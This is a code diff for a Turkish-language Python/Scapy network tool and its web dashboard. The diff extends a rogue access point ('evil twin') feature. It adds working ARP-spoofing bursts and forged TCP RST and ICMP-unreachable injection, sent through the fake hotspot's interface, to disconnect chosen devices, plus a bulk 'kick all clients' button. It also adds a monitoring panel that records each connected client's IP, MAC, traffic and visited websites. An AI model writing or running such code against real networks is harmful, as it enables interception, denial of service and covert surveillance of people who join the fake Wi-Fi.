@@ -1327,38 +1327,38 @@ class DeviceInspector:
         src_mode = src_info["mode"] if src_info else None
         dst_mode = dst_info["mode"] if dst_info else None
 
-        # Ağdan Atılan Cihaz İçin Agresif Çift Yönlü TCP RST + QUIC/UDP Engelleme
+        # Ağdan Atılan Cihaz İçin Agresif Çift Yönlü TCP RST + QUIC/UDP Engelleme (Sahte Wi-Fi Desteği Dahil)
         if src_mode == "block" or dst_mode == "block":
             try:
-                gw_m = (self._get_gw_mac() or "ff:ff:ff:ff:ff:ff").lower()
+                blk_ip = src if src_mode == "block" else dst
+                b_iface, _, b_src_mac, is_rogue_b = self._target_net_ctx(blk_ip)
+                gw_m = (eth_dst if is_rogue_b else (self._get_gw_mac() or "ff:ff:ff:ff:ff:ff")).lower()
                 if pkt.haslayer(TCP):
                     tcp_l = pkt[TCP]
                     if not (tcp_l.flags & 0x04):
-                        # 1) Hedef/sunucu yönüne RST
                         rst_to_src = (
-                            Ether(src=self.own_mac, dst=eth_src) /
+                            Ether(src=b_src_mac, dst=eth_src) /
                             IP(src=dst, dst=src) /
                             TCP(sport=tcp_l.dport, dport=tcp_l.sport,
                                 seq=tcp_l.ack, ack=tcp_l.seq + 1, flags="RA")
                         )
-                        # 2) Karşı tarafa da RST
                         rst_to_dst = (
-                            Ether(src=self.own_mac, dst=(gw_m if src_mode == "block" else eth_src)) /
+                            Ether(src=b_src_mac, dst=(gw_m if src_mode == "block" else eth_src)) /
                             IP(src=src, dst=dst) /
                             TCP(sport=tcp_l.sport, dport=tcp_l.dport,
                                 seq=tcp_l.seq, ack=tcp_l.ack + 1, flags="RA")
                         )
-                        sendp([rst_to_src, rst_to_dst], iface=self.iface)
+                        sendp([rst_to_src, rst_to_dst], iface=b_iface)
                 elif pkt.haslayer(UDP) and src_mode == "block":
                     udp_l = pkt[UDP]
                     icmp_unreach = (
-                        Ether(src=self.own_mac, dst=eth_src) /
+                        Ether(src=b_src_mac, dst=eth_src) /
                         IP(src=dst, dst=src) /
                         __import__("scapy.all", fromlist=["ICMP"]).ICMP(type=3, code=3) /
                         IP(src=src, dst=dst, proto=17) /
                         UDP(sport=udp_l.sport, dport=udp_l.dport)
                     )
-                    sendp(icmp_unreach, iface=self.iface)
+                    sendp(icmp_unreach, iface=b_iface)
             except Exception:
                 pass
             return
@@ -1585,11 +1585,31 @@ class DeviceInspector:
                     pass
         return self.gw_mac
 
+    def _target_net_ctx(self, target_ip):
+        fw = CTX.get("fake_wifi")
+        if fw and fw.active and target_ip and target_ip.startswith("192.168.137.") and not target_ip.endswith(".1"):
+            v_iface = fw.virtual_iface or self.iface
+            v_gw = fw.virtual_ip or "192.168.137.1"
+            v_mac = self.own_mac
+            try:
+                for n, addrs in psutil.net_if_addrs().items():
+                    if n == v_iface:
+                        m_addr = next((a.address.replace(":", "-").lower() for a in addrs if a.family == psutil.AF_LINK), "")
+                        if m_addr:
+                            v_mac = m_addr
+                        break
+            except Exception:
+                pass
+            return v_iface, v_gw, v_mac, True
+        return self.iface, self.gateway_ip, self.own_mac, False
+
     def set_mode(self, target_ip, target_mac, mode):
         if not HAS_SCAPY:
             return False, "Scapy yüklü değil (pip install scapy)"
-        if target_ip in (self.own_ip, self.gateway_ip):
-            return False, "Modem veya kendi bilgisayarınız üzerinde bu işlem yapılamaz!"
+        fw = CTX.get("fake_wifi")
+        v_gw = (fw.virtual_ip or "192.168.137.1") if (fw and fw.active) else None
+        if target_ip in (self.own_ip, self.gateway_ip, v_gw):
+            return False, "Modem, sanal ağ geçidi veya kendi bilgisayarınız üzerinde bu işlem yapılamaz!"
 
         if mode == "normal":
             return self.release(target_ip)
@@ -1652,27 +1672,28 @@ class DeviceInspector:
     def _send_spoof_burst(self, t_ip, t_mac):
         if not HAS_SCAPY or not t_mac:
             return
-        gw_mac = self._get_gw_mac()
+        t_iface, t_gw, t_src_mac, is_rogue = self._target_net_ctx(t_ip)
+        gw_mac = None if is_rogue else self._get_gw_mac()
         clean_mac = t_mac.replace("-", ":").lower()
         try:
             pkts = []
             for op_code in (2, 1):
                 hwd_t = clean_mac if op_code == 2 else "00:00:00:00:00:00"
                 pkts.append(
-                    Ether(src=self.own_mac, dst=clean_mac) / ARP(
+                    Ether(src=t_src_mac, dst=clean_mac) / ARP(
                         op=op_code, pdst=t_ip, hwdst=hwd_t,
-                        psrc=self.gateway_ip, hwsrc=self.own_mac
+                        psrc=t_gw, hwsrc=t_src_mac
                     )
                 )
                 if gw_mac:
                     hwd_g = gw_mac if op_code == 2 else "00:00:00:00:00:00"
                     pkts.append(
-                        Ether(src=self.own_mac, dst=gw_mac) / ARP(
-                            op=op_code, pdst=self.gateway_ip, hwdst=hwd_g,
-                            psrc=t_ip, hwsrc=self.own_mac
+                        Ether(src=t_src_mac, dst=gw_mac) / ARP(
+                            op=op_code, pdst=t_gw, hwdst=hwd_g,
+                            psrc=t_ip, hwsrc=t_src_mac
                         )
                     )
-            sendp(pkts, iface=self.iface, count=7, inter=0.02)
+            sendp(pkts, iface=t_iface, count=7, inter=0.02)
         except Exception as e:
             if not self._arp_err_logged:
                 self._arp_err_logged = True
@@ -1769,43 +1790,46 @@ class DeviceInspector:
                 targets = list(self.modes.items())
             if targets:
                 gw_mac = self._get_gw_mac()
-                batch = []
+                by_iface = {}
                 for t_ip, info in targets:
                     t_mac = info["mac"]
+                    t_iface, t_gw, t_src_mac, is_rogue = self._target_net_ctx(t_ip)
+                    batch = by_iface.setdefault(t_iface, [])
                     batch.append(
-                        Ether(src=self.own_mac, dst=t_mac) / ARP(
+                        Ether(src=t_src_mac, dst=t_mac) / ARP(
                             op=2, pdst=t_ip, hwdst=t_mac,
-                            psrc=self.gateway_ip, hwsrc=self.own_mac
+                            psrc=t_gw, hwsrc=t_src_mac
                         )
                     )
-                    if gw_mac:
+                    if not is_rogue and gw_mac:
                         batch.append(
-                            Ether(src=self.own_mac, dst=gw_mac) / ARP(
-                                op=2, pdst=self.gateway_ip, hwdst=gw_mac,
-                                psrc=t_ip, hwsrc=self.own_mac
+                            Ether(src=t_src_mac, dst=gw_mac) / ARP(
+                                op=2, pdst=t_gw, hwdst=gw_mac,
+                                psrc=t_ip, hwsrc=t_src_mac
                             )
                         )
                     if info.get("mode") == "block" and (tick % 2 == 0):
                         batch.append(
-                            Ether(src=self.own_mac, dst=t_mac) / ARP(
+                            Ether(src=t_src_mac, dst=t_mac) / ARP(
                                 op=1, pdst=t_ip, hwdst="00:00:00:00:00:00",
-                                psrc=self.gateway_ip, hwsrc=self.own_mac
+                                psrc=t_gw, hwsrc=t_src_mac
                             )
                         )
-                        if gw_mac:
+                        if not is_rogue and gw_mac:
                             batch.append(
-                                Ether(src=self.own_mac, dst=gw_mac) / ARP(
-                                    op=1, pdst=self.gateway_ip, hwdst="00:00:00:00:00:00",
-                                    psrc=t_ip, hwsrc=self.own_mac
+                                Ether(src=t_src_mac, dst=gw_mac) / ARP(
+                                    op=1, pdst=t_gw, hwdst="00:00:00:00:00:00",
+                                    psrc=t_ip, hwsrc=t_src_mac
                                 )
                             )
-                if batch:
-                    try:
-                        sendp(batch, iface=self.iface, inter=0.004)
-                    except Exception as e:
-                        if not self._arp_err_logged:
-                            self._arp_err_logged = True
-                            add_event("uyarı", f"ARP döngü hatası: {e}")
+                for b_iface, b_pkts in by_iface.items():
+                    if b_pkts:
+                        try:
+                            sendp(b_pkts, iface=b_iface, inter=0.004)
+                        except Exception as e:
+                            if not self._arp_err_logged:
+                                self._arp_err_logged = True
+                                add_event("uyarı", f"ARP döngü hatası ({b_iface}): {e}")
             self.stop_event.wait(0.07)
 
 
@@ -2100,6 +2124,22 @@ def api_data():
         item["has_critical_vuln"] = any(v.get("severity") in ("Kritik", "Yüksek") for v in open_v)
         devs.append(item)
 
+    rogue_devs = [
+        x for x in devs
+        if x.get("is_rogue_client") or (x.get("ip", "").startswith("192.168.137.") and not x.get("ip", "").endswith(".1"))
+    ]
+    rogue_down_kbps = round(sum(x.get("down_kbps", 0.0) for x in rogue_devs), 1)
+    rogue_up_kbps = round(sum(x.get("up_kbps", 0.0) for x in rogue_devs), 1)
+    rogue_total_bytes = sum((x.get("rx_bytes", 0) + x.get("tx_bytes", 0)) for x in rogue_devs)
+    rogue_ips_set = {x.get("ip") for x in rogue_devs if x.get("ip")}
+    rogue_sites = [s for s in list(DNS_LOGS) if s.get("ip") in rogue_ips_set and not s.get("is_noise")][:40]
+    rogue_events = [
+        e for e in list(EVENTS)
+        if ("SAHTE WI-FI" in e.get("msg", "").upper())
+        or ("ROGUE" in e.get("msg", "").upper())
+        or any(rip in e.get("msg", "") for rip in rogue_ips_set)
+    ][:30]
+
     return {
         "iface": t.iface, "network": str(sc.net), "own_ip": sc.own_ip,
         "gateway": sc.gateway, "target": CTX["target"],
@@ -2114,6 +2154,14 @@ def api_data():
             "password": fw.password if fw else "",
             "virtual_iface": fw.virtual_iface if fw else None,
             "virtual_ip": fw.virtual_ip if fw else None,
+            "client_count": len(rogue_devs),
+            "active_client_count": sum(1 for x in rogue_devs if x.get("active")),
+            "total_down_kbps": rogue_down_kbps,
+            "total_up_kbps": rogue_up_kbps,
+            "total_bytes": rogue_total_bytes,
+            "clients_detail": rogue_devs,
+            "recent_sites": rogue_sites,
+            "events": rogue_events,
         },
         "traffic": {
             "down": t.cur_d, "up": t.cur_u,
@@ -3163,11 +3211,77 @@ body.topo-focus-mode .topo-inspector{max-height:calc(100vh - 235px);height:calc(
     <div class="ap-banner">
       <div style="display:flex;justify-content:space-between;align-items:center;flex-wrap:wrap;gap:14px">
         <div>
-          <div class="brand-sub" style="color:var(--amber)">ROGUE ACCESS POINT / EVIL TWIN LABORATUVARI</div>
-          <h2 style="margin:4px 0;font-size:20px">Sahte Wi-Fi Erişim Noktası Yönetimi</h2>
-          <div style="font-size:12px;color:var(--muted)">Bilgisayarınızı bir erişim noktasına (Hotspot) dönüştürür. Bu ağa bağlanan cihazların tüm trafiği ARP Spoofing gerekmeden doğrudan bu panele akar.</div>
+          <div class="brand-sub" style="color:var(--amber)">SAHTE WI-FI (ROGUE AP) ÖZEL İZLEME VE KONTROL PANELİ</div>
+          <h2 style="margin:4px 0;font-size:20px">Sahte Wi-Fi Bağlı Cihazlar, Trafik ve Erişim Yönetimi</h2>
+          <div style="font-size:12px;color:var(--muted)">Yalnızca sahte Wi-Fi ağına (<span class="mono c-cyan">192.168.137.x</span>) bağlanan istemcileri, anlık hızlarını, toplam verilerini ve ziyaret ettikleri siteleri ayrı olarak izleyin.</div>
         </div>
         <div id="apStatusBadge" class="tag tag-off">YAYIN KAPALI</div>
+      </div>
+    </div>
+
+    <div class="kpi-grid">
+      <div class="kpi">
+        <div class="kpi-lbl"><span>Bağlı Sahte Wi-Fi Cihazı</span><span class="c-amber">AP</span></div>
+        <div class="kpi-val c-amber" id="rogueClientCount">0</div>
+        <div class="kpi-sub" id="rogueActiveCountSub">0 aktif istemci</div>
+      </div>
+      <div class="kpi">
+        <div class="kpi-lbl"><span>Sahte Wi-Fi İndirme</span><span class="c-green">↓ RX</span></div>
+        <div class="kpi-val c-green" id="rogueDownKbps">0.0 Kbps</div>
+        <div class="kpi-sub">Bağlı istemcilerin toplam ↓ hızı</div>
+      </div>
+      <div class="kpi">
+        <div class="kpi-lbl"><span>Sahte Wi-Fi Yükleme</span><span class="c-cyan">↑ TX</span></div>
+        <div class="kpi-val c-cyan" id="rogueUpKbps">0.0 Kbps</div>
+        <div class="kpi-sub">Bağlı istemcilerin toplam ↑ hızı</div>
+      </div>
+      <div class="kpi">
+        <div class="kpi-lbl"><span>Sahte Wi-Fi Veri Toplamı</span><span>IO</span></div>
+        <div class="kpi-val" id="rogueTotalBytes">0 B</div>
+        <div class="kpi-sub" id="rogueSubnetSub">Alt Ağ: 192.168.137.0/24</div>
+      </div>
+    </div>
+
+    <div class="panel" style="margin-bottom:20px">
+      <div class="panel-head">
+        <div>
+          <h2 class="panel-title"><svg class="ico" viewBox="0 0 24 24"><rect x="2" y="3" width="20" height="14" rx="2"/><line x1="8" y1="21" x2="16" y2="21"/><line x1="12" y1="17" x2="12" y2="21"/></svg> Sahte Wi-Fi Ağına Bağlanan Cihazlar ve Trafikleri</h2>
+          <div class="panel-hint">Sahte Wi-Fi ağına kim bağlandı, IP/MAC/cihaz türü nedir, anlık ne kadar veri çekip gönderiyor ve hangi siteye giriyor</div>
+        </div>
+        <button class="btn btn-ghost" onclick="triggerScan()"><svg class="ico ico-sm" viewBox="0 0 24 24"><polyline points="23 4 23 10 17 10"/><path d="M20.49 15a9 9 0 1 1-2.12-9.36L23 10"/></svg> İstemcileri Tara</button>
+      </div>
+      <div class="table-wrap">
+        <table style="min-width:960px">
+          <thead>
+            <tr>
+              <th>İstemci IP</th>
+              <th>Cihaz / Ad</th>
+              <th>MAC / Üretici</th>
+              <th>Anlık Trafik (↓/↑)</th>
+              <th>Toplam Veri</th>
+              <th>Son Site</th>
+              <th>Durum & İşlem</th>
+            </tr>
+          </thead>
+          <tbody id="rogueClientsBody"></tbody>
+        </table>
+      </div>
+    </div>
+
+    <div class="grid-2">
+      <div class="panel">
+        <div class="panel-head">
+          <h2 class="panel-title">🌐 Sahte Wi-Fi Cihazlarının Ziyaret Ettiği Siteler</h2>
+          <span class="panel-hint">Sadece 192.168.137.x istemcileri</span>
+        </div>
+        <div class="feed" id="rogueSitesFeed" style="max-height:280px"></div>
+      </div>
+      <div class="panel">
+        <div class="panel-head">
+          <h2 class="panel-title">📋 Sahte Wi-Fi Olayları</h2>
+          <span class="panel-hint">Bağlanma ve trafik kayıtları</span>
+        </div>
+        <div class="feed" id="rogueEventsFeed" style="max-height:280px"></div>
       </div>
     </div>
 
@@ -3188,6 +3302,8 @@ body.topo-focus-mode .topo-inspector{max-height:calc(100vh - 235px);height:calc(
           <div class="btn-group" style="margin-top:6px">
             <button class="btn btn-norm" id="btnStartAp" onclick="controlFakeWifi('start')"><svg class="ico ico-sm" viewBox="0 0 24 24"><polygon points="5 3 19 12 5 21 5 3"/></svg> Yayını Başlat</button>
             <button class="btn btn-block" id="btnStopAp" onclick="controlFakeWifi('stop')"><svg class="ico ico-sm" viewBox="0 0 24 24"><rect x="5" y="5" width="14" height="14" rx="2"/></svg> Yayını Durdur</button>
+            <button class="btn btn-amber" onclick="bulkRogueKick('block')">${UI_ICONS.ban} Sahte Wi-Fi Cihazlarını At</button>
+            <button class="btn btn-ghost" onclick="bulkRogueKick('normal')">${UI_ICONS.check} Tümünü Geri Al</button>
           </div>
           <div id="apMsg" style="font-size:12px;color:var(--cyan)"></div>
         </div>
@@ -3195,11 +3311,11 @@ body.topo-focus-mode .topo-inspector{max-height:calc(100vh - 235px);height:calc(
 
       <div class="panel">
         <div class="panel-head">
-          <h2 class="panel-title">ℹ️ Teknik Çalışma Mantığı & Donanım Notu</h2>
+          <h2 class="panel-title">ℹ️ Sahte Wi-Fi İzleme Notu</h2>
         </div>
         <div style="font-size:12.5px;color:var(--muted);line-height:1.7">
-          <p><b>1. Doğrudan Trafik Yakalama:</b> Kişi bu sahte Wi-Fi ağına bağlandığında bilgisayarınız sanal bir yönlendirici (<span class="mono c-cyan">192.168.137.1</span>) görevi görür. Cihazlar tablosunda <span class="tag tag-rogue">Sahte Wi-Fi İstemcisi</span> etiketiyle görünür ve girdiği tüm siteler otomatik yakalanır.</p>
-          <p><b>2. Router Dışında Ağdan Atma (802.11 Deauth):</b> Başka bir modeme bağlı cihazı kendi modeminize bağlı olmadan havadan koparmak için Wi-Fi kartınızın <b>Monitor Mode & Packet Injection</b> desteklemesi (harici USB adaptör) gerekir.</p>
+          <p><b>1. İzole Panel:</b> Bu sekme yalnızca sahte Wi-Fi ağına bağlı cihazların kimlik, hız, toplam veri ve site trafiğini gösterir; ana ağ cihazlarıyla karışmaz.</p>
+          <p><b>2. Müdahale ve Odak:</b> Bağlanan bir cihaza tıklayıp <b>Odak</b> ile detay zaman tünelini açabilir veya <b>İzle / Yavaşlat / Ağdan At</b> ile müdahale edebilirsin.</p>
         </div>
       </div>
     </div>
@@ -3475,6 +3591,21 @@ async function triggerScan() {
     await fetch("/api/scan_now", {method: "POST"});
     update();
   } catch (e) {}
+}
+
+
+async function bulkRogueKick(mode) {
+  if (!appData || !appData.fake_wifi) return;
+  const rClients = appData.fake_wifi.clients_detail || [];
+  if (!rClients.length) {
+    showToast("Sahte Wi-Fi ağında bağlı istemci bulunamadı", "info");
+    return;
+  }
+  for (const d of rClients) {
+    await setDeviceMode(d.ip, d.mac, mode, false);
+  }
+  showToast(mode === "block" ? "Sahte Wi-Fi cihazları ağdan atılıyor" : "Sahte Wi-Fi cihazları normale döndürülüyor", "ok");
+  update();
 }
 
 async function controlFakeWifi(action) {
@@ -5376,6 +5507,84 @@ function renderFocusPanel() {
   ], 90, "90 sn önce");
 }
 
+
+function renderRoguePanel() {
+  if (!appData) return;
+  const fw = appData.fake_wifi || {};
+  const rClients = fw.clients_detail || [];
+
+  if ($("rogueClientCount")) $("rogueClientCount").textContent = fw.client_count ?? rClients.length;
+  if ($("rogueActiveCountSub")) $("rogueActiveCountSub").textContent = `${fw.active_client_count ?? 0} aktif istemci`;
+  if ($("rogueDownKbps")) $("rogueDownKbps").textContent = `${(fw.total_down_kbps ?? 0).toFixed(1)} Kbps`;
+  if ($("rogueUpKbps")) $("rogueUpKbps").textContent = `${(fw.total_up_kbps ?? 0).toFixed(1)} Kbps`;
+  if ($("rogueTotalBytes")) $("rogueTotalBytes").textContent = fmtB(fw.total_bytes ?? 0);
+  if ($("rogueSubnetSub")) {
+    const vIp = fw.virtual_ip || "192.168.137.1";
+    $("rogueSubnetSub").textContent = fw.active ? `Sanal GW: ${vIp}` : "Yayın kapalı · 192.168.137.0/24";
+  }
+
+  const tb = $("rogueClientsBody");
+  if (tb) {
+    if (!rClients.length) {
+      tb.innerHTML = '<tr><td colspan="7"><div class="empty-state"><div class="es-icon">📶</div>Sahte Wi-Fi ağına henüz bağlanan cihaz yok.</div></td></tr>';
+    } else {
+      tb.innerHTML = rClients.map(d => {
+        const stBadge = d.control_mode === "block"
+          ? '<span class="tag tag-blk">Ağdan Atıldı</span>'
+          : d.control_mode === "throttle"
+            ? '<span class="tag tag-rogue">Hız Kısıtlı</span>'
+            : d.control_mode === "watch"
+              ? '<span class="tag tag-watch">İzlemede</span>'
+              : d.active
+                ? '<span class="tag tag-on">Aktif</span>'
+                : '<span class="tag tag-off">Pasif</span>';
+        return `<tr>
+          <td class="mono"><b>${escHtml(d.ip)}</b></td>
+          <td><div style="font-weight:600">${escHtml(d.display_name)}</div><div style="font-size:11px;color:var(--muted)">${escHtml(d.device_type)}</div></td>
+          <td><div class="mono">${escHtml(d.mac)}</div><div style="font-size:11px;color:var(--cyan)">${escHtml(d.vendor)}</div></td>
+          <td class="mono"><span class="c-green">↓${d.down_kbps}</span> / <span class="c-cyan">↑${d.up_kbps}</span> <span style="font-size:10px;color:var(--dim)">Kbps</span></td>
+          <td class="mono">${fmtB((d.rx_bytes || 0) + (d.tx_bytes || 0))}</td>
+          <td><span style="color:var(--green);font-weight:500">${escHtml(d.current_app || "-")}</span></td>
+          <td>
+            <div class="btn-group">
+              ${stBadge}
+              <button class="btn btn-watch" style="padding:4px 8px;font-size:11px" onclick="openDeviceFocus('${escHtml(d.ip)}','${escHtml(d.mac)}',true)">Odak</button>
+              <button class="btn btn-block" style="padding:4px 8px;font-size:11px" onclick="setDeviceMode('${escHtml(d.ip)}','${escHtml(d.mac)}','${d.control_mode === 'block' ? 'normal' : 'block'}')">${d.control_mode === 'block' ? 'Geri Al' : 'At'}</button>
+            </div>
+          </td>
+        </tr>`;
+      }).join("");
+    }
+  }
+
+  const sitesBox = $("rogueSitesFeed");
+  if (sitesBox) {
+    const rSites = fw.recent_sites || [];
+    sitesBox.innerHTML = rSites.length
+      ? rSites.map(s => `<div class="site-card">
+          <div class="site-left">
+            <span class="feed-time">${escHtml(s.time)}</span>
+            <span class="site-dev">${escHtml(s.device_name)} (${escHtml(s.ip)})</span>
+            <span class="site-brand">${escHtml(s.brand)}</span>
+            <span class="site-root">${escHtml(s.site)}</span>
+          </div>
+          <span class="feed-proto ${s.proto === 'ENGELLENDİ' ? 'blk' : ''}">${escHtml(s.proto)}</span>
+        </div>`).join("")
+      : '<div style="color:var(--dim);font-size:12px;padding:12px">Sahte Wi-Fi cihazlarından henüz site ziyareti yakalanmadı.</div>';
+  }
+
+  const evBox = $("rogueEventsFeed");
+  if (evBox) {
+    const rEv = fw.events || [];
+    evBox.innerHTML = rEv.length
+      ? rEv.map(e => `<div class="feed-item">
+          <span class="feed-time">${escHtml(e.time)}</span>
+          <span>${escHtml(e.msg)}</span>
+        </div>`).join("")
+      : '<div style="color:var(--dim);font-size:12px;padding:12px">Henüz sahte Wi-Fi olayı yok.</div>';
+  }
+}
+
 function renderFeeds() {
   if (!appData) return;
   const showNoise = $("showNoiseToggle").checked;
@@ -5494,6 +5703,7 @@ async function update() {
     renderOverviewWidgets();
     renderNetworkDensity();
     renderDevices();
+    renderRoguePanel();
     renderFocusPanel();
     renderFeeds();
 
